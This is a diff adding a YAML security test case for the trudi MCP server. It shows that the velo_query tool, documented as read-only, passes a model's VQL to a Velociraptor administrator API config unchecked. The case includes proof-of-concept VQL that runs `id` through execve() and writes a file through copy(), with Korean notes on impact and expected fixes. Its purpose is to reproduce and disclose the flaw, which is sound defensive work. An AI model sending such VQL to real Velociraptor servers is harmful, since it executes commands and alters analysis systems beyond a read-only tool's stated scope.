@@ -1,0 +1,91 @@
+# Matrix case P1013-007: velo.query runs the fixed `velociraptor --api_config
+# <cfg> query --format jsonl <VQL>` with the model's VQL as is
+# (tools/velo.py:489-506 query -> _velo_run, 81-161). The module says the
+# velo.* namespace is read-only (tools/velo.py:1-25) and the tool docstring
+# says "Read-only by intent", leaving enforcement to Velociraptor's ACLs.
+# The API config is made the way trudi's own live-monitoring demo makes it:
+# `config api_client --name trudi-mcp --role administrator`
+# (demo/live-monitoring/scripts/velo-server-entrypoint.sh:65-67).
+# The Velociraptor server is the real binary in the image (0.77.1), started
+# as a service with a config from `velociraptor config generate`; only the
+# datastore and log folders are moved under ${TMP}. In the demo the server
+# runs in its own container on the analysis host; here it runs in the PoC
+# container, so the command and the file below run in the Velociraptor
+# server process, not in the evidence.
+case_id: P1013-007
+problem: P1013
+server: trudi
+variant: trudi-88fbca7
+commit: 88fbca78186b6a0ca40423cf5e37a9dc46ae051e
+display: side-effect
+level: mcp
+realism: possible
+realism_ko: "VQL은 모델 인자다. `velo_query` 설명이 임의 VQL을 받는 조회 도구라고 안내하므로, 모델이 증거 속 지시문이나 스스로 고른 VQL로 `execve`나 `copy` 같은 함수를 넘길 수 있다. API 설정은 trudi 실시간 감시 데모가 만드는 그대로 `administrator` 역할이다."
+coverage: "partial: the Velociraptor server runs in the PoC container instead of trudi's demo velo-server container, so the command and the file write are shown on the Velociraptor server process of the analysis side, not on the SIFT host itself; VQL that reaches the monitored client is not covered (P1014 side)"
+coverage_ko: "Velociraptor 서버를 데모의 별도 컨테이너가 아니라 PoC 컨테이너 안에서 띄웠으므로, 명령 실행과 파일 쓰기는 분석 쪽 Velociraptor 서버 프로세스에서 보였다. SIFT 호스트 자체에서의 실행과, 감시 대상 클라이언트에 닿는 VQL은 다루지 않는다."
+summary: velo_query, documented as read-only, passes the model's VQL unchecked to the Velociraptor API, so execve() runs `id` on the analysis-side Velociraptor server and copy() writes a new file there, both returned as success.
+summary_ko: "읽기 전용이라고 밝힌 `velo_query`가 모델의 VQL을 검사 없이 Velociraptor API로 넘겨, `execve()`로 분석 쪽 Velociraptor 서버에서 `id` 명령이 실행되고 `copy()`로 그 서버에 새 파일이 쓰이며 둘 다 성공으로 돌아온다."
+symptom_ko: "이 서버는 `velo_query`의 VQL을 어떤 검사도 없이 `velociraptor query`에 넘긴다. `execve`로 명령을 실행하는 VQL과 `copy`로 파일을 쓰는 VQL이 모두 `success: true`로 끝난다."
+expected_ko: "읽기 전용이라고 밝힌 조회 도구는 명령 실행, 파일 쓰기, 외부 요청을 하는 VQL 함수와 플러그인을 막거나, 읽기 권한만 가진 API 설정으로만 질의해야 한다."
+impact_ko: "분석 쪽 Velociraptor 서버에서 모델이 준 명령이 실행되고 파일이 쓰인다. 운영자는 `velo.*`가 읽기 전용이라고 알지만 그 도구로 분석 시스템이 바뀐다."
+setup_ko: "이미지의 Velociraptor 0.77.1로 서버 설정을 만들고 데모처럼 `administrator` 역할의 API 설정을 만든 뒤 서버를 띄운다. trudi는 그 API 설정을 `TRUDI_VELO_API_CONFIG`로 쓴다."
+env:
+  TRUDI_CASES_ROOT: ${OUTSIDE}/cases
+  TRUDI_VELO_API_CONFIG: ${TMP}/velo/api.config.yaml
+setup:
+- mkdir -p ${TMP}/velo/ds/fs ${TMP}/velo/ds/logs
+- velociraptor config generate --merge '{"Datastore":{"implementation":"FileBaseDataStore","location":"${TMP}/velo/ds","filestore_directory":"${TMP}/velo/ds/fs"},"Logging":{"output_directory":"${TMP}/velo/ds/logs"}}' > ${TMP}/velo/server.config.yaml
+- velociraptor --config ${TMP}/velo/server.config.yaml config api_client --name trudi-mcp --role administrator ${TMP}/velo/api.config.yaml
+services:
+- name: velo_server
+  ready_port: 8001
+  ready_timeout_s: 90
+  # The real Velociraptor frontend (API on 127.0.0.1:8001), as the demo's
+  # velo-server-entrypoint.sh starts it.
+  text: |
+    #!/bin/sh
+    exec velociraptor --config ${TMP}/velo/server.config.yaml frontend -v
+fixture:
+- path: cases/LIVE-WEB01/analysis
+  root: outside
+  dir: true
+steps:
+- tool: misc_start_execution_log
+  note_ko: "준비: 실시간 감시 사건의 기록을 연다"
+  args:
+    case_id: LIVE-WEB01
+    output_path: ${OUTSIDE}/cases/LIVE-WEB01/analysis/LIVE-WEB01_trace.json
+    case_dir: ${OUTSIDE}/cases/LIVE-WEB01
+    launch_dashboard: false
+- list_tools: true
+  note_ko: "도구 목록에서 `velo_query`의 설명을 본다"
+- tool: velo_query
+  note_ko: "비교 호출: 읽기 질의는 그대로 돈다"
+  timeout_s: 180
+  args:
+    vql: 'SELECT name FROM info()'
+- tool: velo_query
+  note_ko: "결함 호출: 명령을 실행하는 `execve` VQL을 넘긴다"
+  timeout_s: 180
+  args:
+    vql: 'SELECT * FROM execve(argv=["id"])'
+- tool: velo_query
+  note_ko: "결함 호출: 파일을 쓰는 `copy` VQL을 넘긴다"
+  timeout_s: 180
+  args:
+    vql: 'SELECT copy(filename="written by velo_query\n", accessor="data", dest="${OUTSIDE}/vql_written.txt") AS r FROM scope()'
+- run: ls -l ${OUTSIDE}/vql_written.txt
+  note_ko: "Velociraptor 서버가 쓴 파일을 보인다"
+expect:
+- step: 2
+  note_ko: "도구 설명은 `velo_query`를 읽기 전용 의도라고 적는다"
+  contains: Read-only by intent
+- step: 4
+  note_ko: "`execve`가 실행되어 `id`의 출력이 성공으로 돌아온다"
+  regex: '"success": true.*uid=\d+\(\w+\)'
+- step: 5
+  note_ko: "`copy` 질의가 성공으로 끝난다"
+  regex: '"success": true'
+- file_contains: ${OUTSIDE}/vql_written.txt
+  note_ko: "VQL이 분석 쪽에 새 파일을 썼다"
+  text: written by velo_query
